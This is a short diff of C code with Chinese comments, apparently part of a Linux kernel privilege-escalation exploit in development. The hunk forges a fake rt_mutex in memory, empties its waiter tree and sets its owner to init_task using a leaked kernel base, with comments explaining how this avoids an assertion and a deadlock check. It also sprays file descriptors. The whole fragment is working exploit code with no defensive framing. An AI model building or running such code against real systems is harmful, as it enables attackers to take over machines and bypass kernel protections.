@@ -2489,7 +2489,8 @@ static void stamp_waiter(void)
         *(uint64_t *)(fs + 0x58) = 0;                  /* mirror.wait_lock */
         *(uint64_t *)(fs + 0x60) = 0;                  /* ★A490: mirror.waiters.rb_root = 0（空树） */
         *(uint64_t *)(fs + 0x68) = 0;                  /* ★A490: leftmost = 0 ⇒ top_waiter(mirror)=NULL，不触发断言 */
-        *(uint64_t *)(fs + 0x70) = (uint64_t)g_task;   /* mirror.owner = g_task (>1) */
+        *(uint64_t *)(fs + 0x70) = (uint64_t)(g_text + OFF_INIT_TASK);   /* ★A492: owner 固定 = init_task
+                                                              *  必须 >1 且 != top_task(被 boost 的 task)，否则 -EDEADLK 早退 */
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
         { int k; for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break; }
         { long rep = getenv("G12_SPRAY_LOOP") ? strtol(getenv("G12_SPRAY_LOOP"), NULL, 0) : 3; long k2;
